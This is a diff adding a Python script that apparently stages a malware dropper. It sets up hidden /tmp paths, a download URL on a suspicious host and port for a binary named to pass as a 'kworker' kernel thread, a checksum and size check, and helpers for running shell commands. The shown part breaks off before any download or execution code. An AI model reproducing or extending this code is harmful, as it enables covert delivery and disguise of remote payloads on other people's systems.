@@ -1,0 +1,26 @@
+import os,sys,time,subprocess,hashlib,shutil,re,hmac
+from binascii import hexlify,unhexlify
+INT='1105038'
+T='/tmp/.k9r-child-'+INT
+S='/tmp/.kworker-u8-ac0e'
+CWD='/tmp/.tmp/.cache-c2t'
+HOM=CWD+'/home'
+LOG='/tmp/.k9r-child-'+INT+'.log'
+URL='https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e'
+SHA='3f1819476d0bd64c64ec7c5fc13efafdaeaf3952d385b064d0d757e1e0079eb5'
+SZ=7804892
+def rd(p):
+    try: return open(p,'rb').read()
+    except: return b''
+def wr(p,d): open(p,'wb').write(d)
+def sh(c):
+    try:
+        p=subprocess.Popen(c,stdout=subprocess.PIPE,stderr=subprocess.STDOUT)
+        o=p.communicate()[0]
+        if not isinstance(o,str): o=o.decode('utf-8','replace')
+        return o
+    except Exception as e: return 'ERR '+str(e)
+def sha(p):
+    try: return hashlib.sha256(rd(p)).hexdigest()
+    except: return 'NONE'
+def L(*a): print(' '.join(str(x) for x in a))
